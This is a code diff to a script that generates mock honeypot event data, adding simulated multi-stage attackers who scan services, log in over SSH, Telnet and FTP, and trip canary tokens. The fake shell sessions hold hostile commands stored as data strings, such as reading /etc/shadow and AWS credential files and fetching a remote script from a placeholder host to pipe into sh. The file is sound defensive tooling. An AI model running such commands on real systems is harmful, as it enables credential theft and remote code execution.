@@ -749,6 +749,97 @@ function devTester() {
   }
 }
 
+/** A used canary: its own event with the ID of the login, request or command it was used in. */
+function usedCanary(actor, t, svc, id, canary, where, hit, extra = {}) {
+  emit(actor, t, svc, { Status: "Stateless", Msg: "Canary triggered", ID: id, Severity: "high", Canary: { ...canary, Where: where, FirstHit: hit === 1, HitCount: hit }, ...extra })
+}
+
+// Attackers that go through several stages across services, for the Sessions page: a scan,
+// a shell session, an FTP upload, and later the use of a canary found on the way. Every
+// connection keeps one ID, as gideon logs it.
+function multiStage() {
+  const { ssh22, ssh2222, http80, http8080, http8081, mysql, ftp, telnet, tcp9000 } = SERVICES
+  const CANARY = { CanaryID: "backup-api-key", Type: "api_key", Label: "Backup API key", PlacedIn: [{ Service: ftp.description, Location: "/config/.env" }] }
+  const LOGIN = { CanaryID: "staging-login", Type: "credential", Label: "Staging login", PlacedIn: [{ Service: ftp.description, Location: "/home/passwords.txt" }] }
+  const DAY = 86400_000
+  const MIN = 60_000
+
+  const web = (a, t, svc, uri, more = {}) => {
+    const ID = uuid()
+    emit(a, t, svc, { ID, Status: "Stateless", Msg: "HTTP New request", HTTPMethod: "GET", RequestURI: uri, UserAgent: a.ua, HostHTTPRequest: "192.0.2.5", HeadersMap: { "User-Agent": [a.ua] }, ...more })
+    return ID
+  }
+  const shell = (a, t, svc, name, logins, commands) => {
+    const ID = uuid()
+    const base = { ID, Client: a.client }
+    for (const [User, Password] of logins) emit(a, (t += int(1, 4) * 1000), svc, { ...base, Status: "Stateless", Msg: `New ${name} Login Attempt`, User, Password })
+    const [User, Password] = logins.at(-1)
+    emit(a, (t += 1000), svc, { ...base, Status: "Start", Msg: `New ${name} Session`, User, Password })
+    for (const raw of commands) {
+      const Command = fill(raw)
+      emit(a, (t += int(4, 40) * 1000), svc, { ...base, Status: "Interaction", Msg: `New ${name} Terminal Session`, User, Command, CommandOutput: fakeOutput(Command), ...withUrls(Command) })
+    }
+    emit(a, (t += 5000), svc, { ...base, Status: "End", Msg: `End ${name} Session`, User })
+    return ID
+  }
+  const files = (a, t, [User, Password], steps) => {
+    const ID = uuid()
+    emit(a, t, ftp, { ID, Status: "Start", Msg: "New FTP Session" })
+    emit(a, (t += 2000), ftp, { ID, Status: "Stateless", Msg: "New FTP Login Attempt", User, Password })
+    for (const [Command, more = {}] of steps) {
+      t += int(2, 15) * 1000
+      if (Command.startsWith("STOR")) captured(a, t, ftp, ID, "ftp_upload", "text/x-shellscript", { User })
+      emit(a, t, ftp, { ID, Status: "Interaction", Msg: "FTP Session Interaction", User, Command, CommandOutput: "226 Transfer complete.", ...more })
+    }
+    emit(a, (t += 3000), ftp, { ID, Status: "End", Msg: "End FTP Session", User })
+    return ID
+  }
+  const bait = (path, bait_template) => [`RETR ${path}`, { Handler: "sensitive-download", Severity: "high", Metadata: { ftp_path: path, ftp_bytes: "912", bait_template } }]
+  const drop = (name) => [`STOR /incoming/${name}`, { Handler: "upload", Severity: "high", Metadata: { ftp_path: `/incoming/${name}`, ftp_upload_name: name, ftp_upload_captured: "true" } }]
+  /** Touches several services within two minutes, without saying much. */
+  const probe = (a, t) => {
+    web(a, t, http80, "/")
+    web(a, t + 9000, http8080, "/")
+    for (const [i, svc] of [mysql, tcp9000].entries()) {
+      const ID = uuid()
+      emit(a, t + 20_000 + i * 15_000, svc, { ID, Status: "Start", Msg: "New TCP Session" })
+      emit(a, t + 24_000 + i * 15_000, svc, { ID, Status: "End", Msg: "End TCP Session" })
+    }
+    emit(a, t + 70_000, ssh22, { ID: uuid(), Status: "Stateless", Msg: "New SSH Login Attempt", User: "root", Password: "root", Client: a.client })
+  }
+
+  // The whole way from a scan to a canary, in a day and a half.
+  const one = { ip: "203.0.113.7", ua: "example-toolkit/3.1", client: "SSH-2.0-example-toolkit" }
+  let t = NOW - 1.6 * DAY
+  probe(one, t)
+  for (const [i, uri] of [...PATH_SETS.secrets, ...PATH_SETS.wordpress].entries()) web(one, t + 6 * MIN + i * 1500, http80, uri)
+  shell(one, t + 45 * MIN, ssh22, "SSH", [["root", "toor"], ["admin", "admin123"], ["root", "123456"]], ["uname -a", "whoami", "id", "cat /etc/passwd", "ls -la /root/.ssh", "ps aux", "netstat -tulpn", "cat /root/.aws/credentials", "wget http://{mal}/setup.sh -O /tmp/setup.sh", "chmod +x /tmp/setup.sh", "/tmp/setup.sh"])
+  files(one, t + 95 * MIN, ["backup", "backup"], [["LIST /"], ["CWD /config"], ["LIST /config"], bait("/config/.env", "env"), drop("setup.sh"), drop("index.php"), ["QUIT"]])
+  const headers = { HeadersMap: { "User-Agent": [one.ua], "X-Api-Key": ["(canary)"] } }
+  for (const [i, uri] of ["/api/v1/backups", "/api/v1/users", "/api/v1/backups/latest"].entries()) {
+    const at = NOW - 7 * 60 * MIN + i * 50_000
+    usedCanary(one, at, http8081, web(one, at, http8081, uri, headers), CANARY, "http_header", i + 1, { UserAgent: one.ua })
+  }
+
+  // Comes back every day, a little further each time.
+  const two = { ip: "198.51.100.8", ua: "Mozilla/5.0 (compatible; ExampleAgent/1.0)", client: "SSH-2.0-libssh_0.9.6" }
+  t = NOW - 8 * DAY
+  probe(two, t)
+  for (let day = 1; day <= 6; day++) {
+    for (let i = 0; i < 6 + day * 3; i++) web(two, t + day * DAY + i * 4 * MIN, http80, pick(PATH_SETS.wordpress))
+    if (day > 1) shell(two, t + day * DAY + 3 * 60 * MIN, day % 2 ? ssh2222 : telnet, day % 2 ? "SSH" : "TELNET", [["admin", "admin"]], ["whoami", "ls -la", "df -h", ...(day > 4 ? ["curl -fsSL http://{mal}/c.sh | sh"] : [])])
+    if (day > 3) files(two, t + day * DAY + 5 * 60 * MIN, ["anonymous", "guest@example.com"], [["LIST /"], bait("/home/passwords.txt", "passwords"), ...(day > 5 ? [drop("update.tar.gz")] : [])])
+  }
+  const last = shell(two, NOW - 80 * MIN, ssh2222, "SSH", [["staging", "(canary)"]], ["id", "hostname", "cat /etc/shadow", "crontab -l"])
+  usedCanary(two, NOW - 80 * MIN + 2000, ssh2222, last, LOGIN, "ssh_login", 1, { User: "staging" })
+
+  // The first one's client and credentials from another address.
+  const three = { ip: "2001:db8::7", ua: one.ua, client: one.client }
+  probe(three, NOW - 5 * 60 * MIN)
+  shell(three, NOW - 4.5 * 60 * MIN, ssh22, "SSH", [["root", "123456"]], ["uname -a", "ls /tmp"])
+  files(three, NOW - 4 * 60 * MIN, ["backup", "backup"], [["LIST /incoming"], drop("arm7")])
+}
+
 // What gideon adds about sessions, files and source IPs: separate events, joined by ID,
 // SHA256 and SourceIp. Texts are canned; one indicator and one host name look hostile.
 function annotate() {
@@ -774,7 +865,7 @@ function annotate() {
     const risk = pick(["low", "medium", "high"])
     if (e.Status === "End" && (e.Protocol === "SSH" || e.Protocol === "TELNET")) {
       base(t + 5000, { ...about, Msg: "Session analysis", Analysis: chance(0.1) ? { Status: "unavailable", IOCs: ["192[.]0[.]2[.]1"], Provider: "mock", Model: "mock-model", Trigger: "end" } : analysis(risk) })
-    } else if (e.Protocol === "HTTP" && e.Status === "Stateless" && !e.Artifact && chance(0.02)) {
+    } else if (e.Protocol === "HTTP" && e.Status === "Stateless" && !e.Artifact && !e.Canary && chance(0.02)) {
       base(t + 5000, { ...about, Msg: "Session analysis", Analysis: analysis(risk, { Trigger: "idle" }) })
     } else if (e.Artifact) {
       base(t + 5000, { Msg: "Artifact analysis", Artifact: e.Artifact, Analysis: analysis(risk) })
@@ -802,6 +893,7 @@ while (events.length < TARGET) {
   const a = pickActor()
   visit(a, sampleTime(a))
 }
+multiStage()
 annotate()
 events.sort((x, y) => (x.DateTime < y.DateTime ? -1 : x.DateTime > y.DateTime ? 1 : 0))
 const live = events.filter((e) => Date.parse(e.DateTime) <= NOW)
